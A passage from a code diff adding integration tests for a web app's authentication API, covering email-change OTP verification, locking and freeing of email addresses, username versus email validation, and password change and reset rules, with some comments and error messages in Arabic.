+        .send({ userId: subId1, currentEmail: emailA, newEmail: emailB, username: user1, isUnverified: true });
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+      await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: subId1, otp: otp1, currentEmail: emailA, newEmail: emailB, username: user1 });
+
+      // Account 2 (Online) changes C -> A (taking freed Email A)
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: u2Id, currentEmail: emailC, newEmail: emailA, username: user2, isUnverified: true });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+
+      const verify2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: u2Id, otp: otp2, currentEmail: emailC, newEmail: emailA, username: user2 });
+      expect(verify2.status).toBe(200);
+      expect(verify2.body.user.email).toBe(emailA);
+
+      // Login check
+      const login2 = await request(server).post('/api/auth/login').send({ identifier: emailA, password });
+      expect(login2.status).toBe(200);
+      expect(login2.body.user.username).toBe(user2);
+    });
+
+    it('locks the new email across the entire server: cannot be registered or used for email change by another account', async () => {
+      const uEmailOrig = `lock_orig_${timestamp}@example.com`;
+      const uEmailNew = `lock_new_${timestamp}@example.com`;
+      const uUser = `lock_usr_${timestamp}`;
+
+      // 1. Register user
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uUser,
+          email: uEmailOrig,
+          password: 'Password123!',
+          name: 'Lock User',
+        });
+      expect(reg.body.success).toBe(true);
+      const uId = reg.body.user.id;
+
+      // Reset rate-limits
+      await request(server).post('/api/test/reset');
+
+      // 2. Change email to uEmailNew
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: uId,
+          currentEmail: uEmailOrig,
+          newEmail: uEmailNew,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const otp = await fetchTestOtp(uEmailNew, otpReq.body?.code);
+      expect(otp).toBeTruthy();
+
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: uId,
+          otp,
+          currentEmail: uEmailOrig,
+          newEmail: uEmailNew,
+          username: uUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+
+      // 3. Verification: NO other account can register using uEmailNew
+      const attemptReg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `intruder_${timestamp}`,
+          email: uEmailNew,
+          password: 'Password123!',
+          name: 'Intruder',
+        });
+      expect([409, 400]).toContain(attemptReg.status);
+      expect(attemptReg.body.success).toBe(false);
+
+      // 4. Verification: NO other account can change their email to uEmailNew
+      await request(server).post('/api/test/reset');
+      const attemptChange = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: testUserA.id,
+          currentEmail: testUserA.email,
+          newEmail: uEmailNew, // Already taken by uUser!
+          isUnverified: true,
+        });
+      expect([409, 400]).toContain(attemptChange.status);
+      expect(attemptChange.body.success).toBe(false);
+
+      // 5. Verification: AccountList cannot sync a new sub-account with uEmailNew for another owner
+      const attemptSubSync = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `another_owner_${timestamp}`,
+          accounts: [
+            {
+              id: `sub_illegal_${timestamp}`,
+              name: 'Illegal Sub',
+              username: `sub_illegal_${timestamp}`,
+              email: uEmailNew,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(attemptSubSync.status).toBe(200);
+      const checkSubTaken = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: uEmailNew, userId: `another_owner_${timestamp}` });
+      expect(checkSubTaken.body.emailTaken).toBe(true);
+    });
+
+    it('allows the old replaced email to be reused in AccountList, new registrations, and email changes', async () => {
+      const rEmailOld = `reused_old_${timestamp}@example.com`;
+      const rEmailNew = `reused_new_${timestamp}@example.com`;
+      const rUser = `reused_usr_${timestamp}`;
+
+      // 1. Register user
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: rUser,
+          email: rEmailOld,
+          password: 'Password123!',
+          name: 'Reuser User',
+        });
+      expect(reg.body.success).toBe(true);
+      const rId = reg.body.user.id;
+
+      await request(server).post('/api/test/reset');
+
+      // 2. Change email from rEmailOld to rEmailNew
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: rId,
+          currentEmail: rEmailOld,
+          newEmail: rEmailNew,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const otp = await fetchTestOtp(rEmailNew, otpReq.body?.code);
+      expect(otp).toBeTruthy();
+
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: rId,
+          otp,
+          currentEmail: rEmailOld,
+          newEmail: rEmailNew,
+          username: rUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+
+      // 3. Re-use rEmailOld in AccountList for a sub-account!
+      const subSyncRes = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: testUserA.id,
+          accounts: [
+            {
+              id: `sub_reused_${timestamp}`,
+              name: 'Sub with Freed Old Email',
+              username: `sub_reused_${timestamp}`,
+              email: rEmailOld, // Using the freed old email!
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(subSyncRes.status).toBe(200);
+
+      // 4. Verify check-availability for rEmailOld confirms it belongs to testUserA's sub-account now
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: rEmailOld, userId: testUserA.id });
+      expect(checkRes.status).toBe(200);
+      expect(checkRes.body.emailChecked).toBe(true);
+    });
+
+    it('when changing email of an account from AccountList, locks the new email server-wide from being used by new registration or any other account', async () => {
+      const subAccUser = `sub_ch_user_${timestamp}`;
+      const subAccOldEmail = `sub_ch_old_${timestamp}@example.com`;
+      const subAccNewEmail = `sub_ch_new_${timestamp}@example.com`;
+      const ownerId = `owner_sub_change_${timestamp}`;
+
+      // 1. Create sub-account in AccountList
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: ownerId,
+          accounts: [
+            {
+              id: `acc_sub_ch_${timestamp}`,
+              name: 'Sub Change Account',
+              username: subAccUser,
+              email: subAccOldEmail,
+              mode: 'ONLINE',
+              emailVerified: true,
+            },
+          ],
+        });
+
+      await request(server).post('/api/test/reset');
+
+      // 2. Request email change OTP for this AccountList sub-account to subAccNewEmail
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: `acc_sub_ch_${timestamp}`,
+          currentEmail: subAccOldEmail,
+          newEmail: subAccNewEmail,
+          username: subAccUser,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const code = await fetchTestOtp(subAccNewEmail, otpReq.body?.code);
+      expect(code).toBeTruthy();
+
+      // 3. Verify OTP and complete email change
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: `acc_sub_ch_${timestamp}`,
+          otp: code,
+          currentEmail: subAccOldEmail,
+          newEmail: subAccNewEmail,
+          username: subAccUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+
+      // 4. Verify new email is locked server-wide: new registration cannot take it!
+      const attemptRegNew = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `int_${String(timestamp).slice(-8)}`,
+          email: subAccNewEmail,
+          password: 'Password123!',
+          name: 'Intruder New',
+        });
+      expect([409, 400]).toContain(attemptRegNew.status);
+      expect(attemptRegNew.body.success).toBe(false);
+
+      // 5. Another account cannot change their email to subAccNewEmail either!
+      await request(server).post('/api/test/reset');
+      const attemptChangeOther = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: testUserA.id,
+          currentEmail: testUserA.email,
+          newEmail: subAccNewEmail,
+          isUnverified: true,
+        });
+      expect([409, 400]).toContain(attemptChangeOther.status);
+      expect(attemptChangeOther.body.success).toBe(false);
+    });
+
+    it('when changing email of an account from AccountList, the replaced old email can be immediately reused to register a new account or change another account email', async () => {
+      const subReuserId = `owner_sub_reuse_${timestamp}`;
+      const subUser = `sub_reuse_user_${timestamp}`;
+      const subEmailOld = `sub_reuse_old_${timestamp}@example.com`;
+      const subEmailNew = `sub_reuse_new_${timestamp}@example.com`;
+
+      // 1. Setup sub-account in AccountList
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: subReuserId,
+          accounts: [
+            {
+              id: `acc_sub_reuse_${timestamp}`,
+              name: 'Sub Reuse Account',
+              username: subUser,
+              email: subEmailOld,
+              mode: 'ONLINE',
+              emailVerified: true,
+            },
+          ],
+        });
+
+      await request(server).post('/api/test/reset');
+
+      // 2. Change email of this sub-account to subEmailNew
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: `acc_sub_reuse_${timestamp}`,
+          currentEmail: subEmailOld,
+          newEmail: subEmailNew,
+          username: subUser,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const subOtp = await fetchTestOtp(subEmailNew, otpReq.body?.code);
+      expect(subOtp).toBeTruthy();
+
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: `acc_sub_reuse_${timestamp}`,
+          otp: subOtp,
+          currentEmail: subEmailOld,
+          newEmail: subEmailNew,
+          username: subUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+
+      // 3. Verify that subEmailOld is 100% freed and can be reused to register a brand new account!
+      const checkFreedOld = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: subEmailOld });
+      expect(checkFreedOld.body.emailTaken).toBe(false);
+
+      const regWithFreedOld = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `ben_${String(timestamp).slice(-8)}`,
+          email: subEmailOld,
+          password: 'Password123!',
+          name: 'Freed Old Email Beneficiary',
+        });
+      expect([200, 201]).toContain(regWithFreedOld.status);
+      expect(regWithFreedOld.body.success).toBe(true);
+    });
+
+    it('strictly rejects login using the old replaced email and prevents dual-email access to the same account', async () => {
+      const dualOldEmail = `dual_old_${timestamp}@example.com`;
+      const dualNewEmail = `dual_new_${timestamp}@example.com`;
+      const dualUser = `dual_usr_${timestamp}`;
+      const dualPass = 'DualSecretPass999!';
+
+      // 1. Register a dedicated user with dualOldEmail
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: dualUser,
+          email: dualOldEmail,
+          password: dualPass,
+          name: 'Dual Email Test User',
+        });
+      expect(regRes.body.success).toBe(true);
+      const dUserId = regRes.body.user.id;
+
+      await request(server).post('/api/test/reset');
+
+      // 2. Change the email from dualOldEmail to dualNewEmail
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: dUserId,
+          currentEmail: dualOldEmail,
+          newEmail: dualNewEmail,
+          username: dualUser,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const dOtp = await fetchTestOtp(dualNewEmail, otpReq.body?.code);
+      expect(dOtp).toBeTruthy();
+
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: dUserId,
+          otp: dOtp,
+          currentEmail: dualOldEmail,
+          newEmail: dualNewEmail,
+          username: dualUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+      expect(verifyRes.body.user.email).toBe(dualNewEmail);
+
+      // 3. CRITICAL CHECK: Attempting to log in using the OLD replaced email MUST be strictly rejected!
+      const oldEmailLogin = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: dualOldEmail,
+          password: dualPass,
+        });
+      expect(oldEmailLogin.status).toBe(401);
+      expect(oldEmailLogin.body.success).toBe(false);
+      expect(oldEmailLogin.body.token).toBeUndefined();
+      expect(oldEmailLogin.body.user).toBeUndefined();
+
+      // 4. Verification: Login with the NEW email MUST succeed
+      const newEmailLogin = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: dualNewEmail,
+          password: dualPass,
+        });
+      expect(newEmailLogin.status).toBe(200);
+      expect(newEmailLogin.body.success).toBe(true);
+      expect(newEmailLogin.body.user?.email).toBe(dualNewEmail);
+      expect(newEmailLogin.body.token).toBeDefined();
+
+      // 5. Verification: Login with username MUST succeed and reflect newEmail
+      const usernameLogin = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: dualUser,
+          password: dualPass,
+        });
+      expect(usernameLogin.status).toBe(200);
+      expect(usernameLogin.body.success).toBe(true);
+      expect(usernameLogin.body.user?.email).toBe(dualNewEmail);
+    });
+
+    it('strictly prevents claiming old replaced email is registered to another account when creating a new account or adding from AccountList', async () => {
+      const replacedEmail = `replaced_old_${timestamp}@example.com`;
+      const replacedNewEmail = `replaced_new_${timestamp}@example.com`;
+      const originalUser = `orig_usr_${timestamp}`;
+
+      // 1. Register initial account
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: originalUser,
+          email: replacedEmail,
+          password: 'Password123!',
+          name: 'Original Account Owner',
+        });
+      expect(regRes.body.success).toBe(true);
+      const origId = regRes.body.user.id;
+
+      await request(server).post('/api/test/reset');
+
+      // 2. Perform verified email change
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: origId,
+          currentEmail: replacedEmail,
+          newEmail: replacedNewEmail,
+          username: originalUser,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const code = await fetchTestOtp(replacedNewEmail, otpReq.body?.code);
+      expect(code).toBeTruthy();
+
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: origId,
+          otp: code,
+          currentEmail: replacedEmail,
+          newEmail: replacedNewEmail,
+          username: originalUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+
+      // 3. CHECK A: Check availability for the old replaced email
+      // Must NOT claim this email is taken by another account!
+      const availCheck = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: replacedEmail,
+        });
+      expect(availCheck.status).toBe(200);
+      expect(availCheck.body.emailTaken).toBe(false);
+
+      // 4. CHECK B: Register a brand new account with the old replaced email
+      // Must NOT fail with "هذا الايميل مسجل لحساب آخر" or 409
+      const newAccReg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `new_owner_${timestamp}`,
+          email: replacedEmail,
+          password: 'Password123!',
+          name: 'New Account Owner With Freed Email',
+        });
+      expect([200, 201]).toContain(newAccReg.status);
+      expect(newAccReg.body.success).toBe(true);
+      expect(newAccReg.body.error).toBeUndefined();
+
+      // 5. CHECK C: In AccountList, syncing another account with a freed old email must be accepted
+      const secondFreedOld = `sub_freed_old_${timestamp}@example.com`;
+      const secondFreedNew = `sub_freed_new_${timestamp}@example.com`;
+
+      // Register second owner
+      const reg2 = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `owner2_${timestamp}`,
+          email: secondFreedOld,
+          password: 'Password123!',
+          name: 'Second Owner',
+        });
+      const id2 = reg2.body.user.id;
+      await request(server).post('/api/test/reset');
+
+      // Change email of second owner
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: id2,
+          currentEmail: secondFreedOld,
+          newEmail: secondFreedNew,
+          username: `owner2_${timestamp}`,
+          isUnverified: true,
+        });
+      const code2 = await fetchTestOtp(secondFreedNew, otpReq2.body?.code);
+      await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: id2,
+          otp: code2,
+          currentEmail: secondFreedOld,
+          newEmail: secondFreedNew,
+          username: `owner2_${timestamp}`,
+        });
+
+      // Now create an account in AccountList using secondFreedOld
+      const subSync = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: origId,
+          accounts: [
+            {
+              id: `acc_sub_reused_${timestamp}`,
+              name: 'Sub Account Freed Email',
+              username: `sub_reuse_${timestamp}`,
+              email: secondFreedOld,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(subSync.status).toBe(200);
+
+      // Verify availability check in AccountList does not flag it as registered to another account
+      const checkSub = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: secondFreedOld,
+          userId: origId,
+        });
+      expect(checkSub.status).toBe(200);
+      expect(checkSub.body.emailTaken).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 4. تفريق اسم المستخدم (Username) عن الإيميل بشكل مستقل
+  // =========================================================================
+  describe('4. Username vs Email Separation & Independent Validation', () => {
+    it('evaluates username availability independently from email', async () => {
+      // Taken username, brand new available email
+      const res1 = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: testUserA.username,
+          email: `brand_new_${timestamp}@example.com`,
+        });
+      expect(res1.body.usernameChecked).toBe(true);
+      expect(res1.body.usernameTaken).toBe(true);
+      expect(res1.body.emailChecked).toBe(true);
+      expect(res1.body.emailTaken).toBe(false);
+    });
+
+    it('evaluates email availability independently from username', async () => {
+      // Available new username, taken email
+      const res2 = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: `brand_new_username_${timestamp}`,
+          email: testUserA.email,
+        });
+      expect(res2.body.usernameChecked).toBe(true);
+      expect(res2.body.usernameTaken).toBe(false);
+      expect(res2.body.emailChecked).toBe(true);
+      expect(res2.body.emailTaken).toBe(true);
+    });
+
+    it('only checks username if email is omitted, and vice-versa', async () => {
+      const userOnly = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ username: testUserA.username });
+      expect(userOnly.body.usernameChecked).toBe(true);
+      expect(userOnly.body.usernameTaken).toBe(true);
+      expect(userOnly.body.emailChecked).toBe(false);
+      expect(userOnly.body.emailTaken).toBe(false);
+
+      const emailOnly = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: testUserA.email });
+      expect(emailOnly.body.usernameChecked).toBe(false);
+      expect(emailOnly.body.usernameTaken).toBe(false);
+      expect(emailOnly.body.emailChecked).toBe(true);
+      expect(emailOnly.body.emailTaken).toBe(true);
+    });
+
+    it('applies strict username-specific formatting rules without confusing with email', async () => {
+      // Username containing @ or spaces should fail username validation
+      const invalidUsernameRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: 'invalid@user name',
+          email: `valid_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Invalid Username User',
+        });
+      expect(invalidUsernameRes.status).toBe(400);
+      expect(invalidUsernameRes.body.success).toBe(false);
+      expect(invalidUsernameRes.body.error).toMatch(/اسم المستخدم/);
+
+      // Email missing @ or invalid domain should fail email validation
+      const invalidEmailRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `validuser_${timestamp}`,
+          email: 'not-an-email',
+          password: 'Password123!',
+          name: 'Invalid Email User',
+        });
+      expect(invalidEmailRes.status).toBe(400);
+      expect(invalidEmailRes.body.success).toBe(false);
+      expect(invalidEmailRes.body.error).toMatch(/البريد الإلكتروني/);
+    });
+
+    it('allows login by username OR email while keeping them strictly identified', async () => {
+      // Login with Username
+      const loginUser = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: testUserA.password,
+        });
+      expect([200, 201]).toContain(loginUser.status);
+      expect(loginUser.body.success).toBe(true);
+      expect(loginUser.body.user.username).toBe(testUserA.username);
+
+      // Login with Email
+      const loginEmail = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.email,
+          password: testUserA.password,
+        });
+      expect([200, 201]).toContain(loginEmail.status);
+      expect(loginEmail.body.success).toBe(true);
+      expect(loginEmail.body.user.email).toBe(testUserA.email);
+    });
+  });
+
+  // =========================================================================
+  // 5. أمان تغيير واستعادة كلمة المرور (Password Security & Verification Guard)
+  // =========================================================================
+  describe('5. Password Change & Reset Security', () => {
+    it('rejects password change (Method 1) when old password is wrong', async () => {
+      const res = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          email: testUserA.email,
+          username: testUserA.username,
+          oldPassword: 'WrongPassword999!',
+          newPassword: 'BrandNewPassword123!',
+          confirmPassword: 'BrandNewPassword123!',
+        });
+
+      expect([401, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toMatch(/قديمة|غير صحيحة|invalid|incorrect/i);
+    });
+
+    it('rejects password change if new password is identical to old password', async () => {
+      const res = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          email: testUserA.email,
+          username: testUserA.username,
+          oldPassword: testUserA.password,
+          newPassword: testUserA.password, // Identical!
+          confirmPassword: testUserA.password,
+        });
+
+      expect([400, 422]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toMatch(/مطابقة|different|same/i);
+    });
+
+    it('allows password change (Method 1) when old password is correct', async () => {
+      const updatedPass = 'BrandNewPassword789!';
+      const res = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          email: testUserA.email,
+          username: testUserA.username,
+          oldPassword: testUserA.password,
+          newPassword: updatedPass,
+          confirmPassword: updatedPass,
+        });
+
+      expect(res.status).toBe(200);
+      expect(res.body.success).toBe(true);
+
+      // Verify that login works with the updated password
+      const loginCheck = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: updatedPass,
+        });
+      expect(loginCheck.body.success).toBe(true);
+
+      // Revert password back for testUserA stability
+      await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          email: testUserA.email,
+          username: testUserA.username,
+          oldPassword: updatedPass,
+          newPassword: testUserA.password,
+          confirmPassword: testUserA.password,
+        });
+    });
+
+    it('blocks password reset via email (Method 2) for non-existent account (HTTP 404)', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({
+          email: `ghost_${timestamp}_never_registered@example.com`,
+        });
+
+      expect(res.status).toBe(404);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toMatch(/غير مسجل|لم يتم العثور|not found/i);
+    });
+
+    it('strictly rejects password reset requests providing username instead of registered email (HTTP 400)', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({
+          username: 'some_arbitrary_username',
+        });
+      expect(res.status).toBe(400);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toMatch(/البريد الإلكتروني|email/i);
+    });
+
+    it('blocks password reset via email (Method 2) if account is unverified (HTTP 403)', async () => {
+      const unverifiedUser = {
+        username: `unverified_${timestamp}`,
+        email: `unverified_${timestamp}@example.com`,
+        password: 'Password123!',
+        name: 'Unverified User',
+      };
+      // Register directly without confirming email OTP (emailVerified: false)
+      await request(server).post('/api/auth/register-init').send(unverifiedUser);
+
+      // Attempt to request password reset OTP via unverified email
+      const resetAttempt = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: unverifiedUser.email });
+
+      expect(resetAttempt.status).toBe(403);
+      expect(resetAttempt.body.success).toBe(false);
+      expect(resetAttempt.body.error).toMatch(/غير موثق|not verified/i);
+    });
+
+    it('allows password reset via email (Method 2) for verified account, verifies OTP, and sets new password', async () => {
+      const verifiedTarget = {
+        username: `verpass_${timestamp}`,
+        email: `verpass_${timestamp}@example.com`,
+        password: 'Password123!',
+        name: 'Verified Pass User',
+      };
+      const reg = await request(server).post('/api/auth/register-init').send(verifiedTarget);
+      const userId = reg.body.user.id;
+
+      // Verify the account email first
+      const verOtpRes = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: verifiedTarget.email, userId });
+      expect(verOtpRes.body.success).toBe(true);
+      const verCode = await fetchTestOtp(verifiedTarget.email, verOtpRes.body?.code);
+      expect(verCode).toBeTruthy();
+
+      const confirmVer = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: verifiedTarget.email, userId, otp: verCode });
+      expect(confirmVer.body.success).toBe(true);
+
+      // Reset rate limit before next OTP request
+      await request(server).post('/api/test/reset');
+
+      // Now request password reset OTP for this verified account
+      const resetOtpRes = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: verifiedTarget.email, userId });
+
+      expect(resetOtpRes.status).toBe(200);
+      expect(resetOtpRes.body.success).toBe(true);
+      const resetCode = await fetchTestOtp(verifiedTarget.email, resetOtpRes.body?.code);
+      expect(resetCode).toBeTruthy();
+
+      // Confirm OTP and set new password
+      const brandNewPass = 'TotallyNewPassword123!';
+      const confirmReset = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({
+          email: verifiedTarget.email,
+          userId,
+          otp: resetCode,
+          newPassword: brandNewPass,
+          confirmPassword: brandNewPass,
+        });
+
+      expect(confirmReset.body.success).toBe(true);
+      expect(confirmReset.body.inCoolDown).toBe(true);
+      expect(confirmReset.body.coolDownHours).toBe(24);
+
+      // Attempt login with OLD password -> MUST FAIL WITH 401
+      const oldLogin = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: verifiedTarget.email,
+          password: verifiedTarget.password,
+        });
+      expect(oldLogin.status).toBe(401);
+      expect(oldLogin.body.success).toBe(false);
+
+      // Login with newly reset password -> MUST SUCCEED
+      const newLogin = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: verifiedTarget.email,
+          password: brandNewPass,
+        });
+      expect(newLogin.body.success).toBe(true);
+
+      // Changing password again via Method 1 (Direct with Old Password):
+      // Trying older original password MUST FAIL with 401
+      const failChangeOld = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId,
+          oldPassword: verifiedTarget.password,
+          newPassword: 'EvenNewerPassword2026!',
+          confirmPassword: 'EvenNewerPassword2026!',
+        });
+      expect(failChangeOld.status).toBe(401);
+
+      // Changing with newly updated brandNewPass succeeds!
+      const succeedChange = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId,
+          oldPassword: brandNewPass,
+          newPassword: 'EvenNewerPassword2026!',
+          confirmPassword: 'EvenNewerPassword2026!',
+        });
+      expect(succeedChange.status).toBe(200);
+      expect(succeedChange.body.inCoolDown).toBe(true);
+      expect(succeedChange.body.coolDownHours).toBe(24);
+
+      // After 2nd change, trying brandNewPass as old password now fails with 401
+      const failBrandNewPass = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId,
+          oldPassword: brandNewPass,
+          newPassword: 'ThirdPassword2026!X',
+          confirmPassword: 'ThirdPassword2026!X',
+        });
+      expect(failBrandNewPass.status).toBe(401);
+    });
+
+    it('rejects password change via old password for passwordless sub-accounts and requires OTP reset', async () => {
+      const pwlessUsername = `pwless_${timestamp}`;
+      const pwlessEmail = `pwless_${timestamp}@example.com`;
+
+      // 1. Create a sub-account with no password
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_pwl`,
+          accounts: [
+            {
+              id: `acc_pwless_${timestamp}`,
+              name: 'Passwordless Sub',
+              username: pwlessUsername,
+              email: pwlessEmail,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+
+      // 2. Attempt direct password change with empty or arbitrary old password
+      const changeAttempt = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          username: pwlessUsername,
+          email: pwlessEmail,
+          oldPassword: 'AnyOldPassword123!',
+          newPassword: 'BrandNewSecure123!',
+          confirmPassword: 'BrandNewSecure123!',
+        });
+
+      expect([400, 401, 403]).toContain(changeAttempt.status);
+      expect(changeAttempt.body.success).toBe(false);
+      expect(changeAttempt.body.error).toMatch(/استعادة|البريد|لا يملك كلمة مرور|رمز/i);
+    });
+
+    it('enforces forgot-password email isolation on regular account: rejects old replaced email with 404, accepts new verified email with 200', async () => {
+      const regUser = {
+        username: `reg_iso_${timestamp}`,
+        email: `reg_old_${timestamp}@fairshare-test.org`,
+        password: 'Password123!',
+        name: 'Regular Isolation Tester',
+      };
+      const regRes = await request(server).post('/api/auth/register-init').send(regUser);
+      const userId = regRes.body.user.id;
+
+      // 1. Verify initial email
+      const verOtp = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: regUser.email, userId });
+      const verCode = await fetchTestOtp(regUser.email, verOtp.body?.code);
+      await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: regUser.email, userId, otp: verCode });
+
+      // 2. Change email to new email
+      await request(server).post('/api/test/reset');
+      const newEmail = `reg_new_${timestamp}@fairshare-test.org`;
+      const chgOtpRes = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({ userId, currentEmail: regUser.email, newEmail, isUnverified: false });
+      const chgCode = await fetchTestOtp(regUser.email, chgOtpRes.body?.code) || await fetchTestOtp(newEmail);
+      const verifyChg = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId, otp: chgCode, currentEmail: regUser.email, newEmail });
+      expect(verifyChg.body.success).toBe(true);
+
+      // Verify the new email
+      await request(server).post('/api/test/reset');
+      const verNewOtp = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: newEmail, userId });
+      const verNewCode = await fetchTestOtp(newEmail, verNewOtp.body?.code);
+      await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: newEmail, userId, otp: verNewCode });
+
+      // 3. Attempt forgot-password with OLD replaced email -> MUST RETURN 404
+      await request(server).post('/api/test/reset');
+      const oldResetAttempt = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: regUser.email });
+      expect(oldResetAttempt.status).toBe(404);
+      expect(oldResetAttempt.body.success).toBe(false);
+
+      // 4. Attempt forgot-password with NEW verified email -> MUST RETURN 200
+      const newResetAttempt = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: newEmail });
+      expect(newResetAttempt.status).toBe(200);
+      expect(newResetAttempt.body.success).toBe(true);
+      const resetOtp = await fetchTestOtp(newEmail, newResetAttempt.body?.code);
+      expect(resetOtp).toBeTruthy();
+
+      // 5. Complete password reset with new email
+      const newPass = 'BrandNewP@ssw0rd!2026';
+      const confirmReset = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({
+          email: newEmail,
+          userId,
+          otp: resetOtp,
+          newPassword: newPass,
+          confirmPassword: newPass,
+        });
+      expect(confirmReset.body.success).toBe(true);
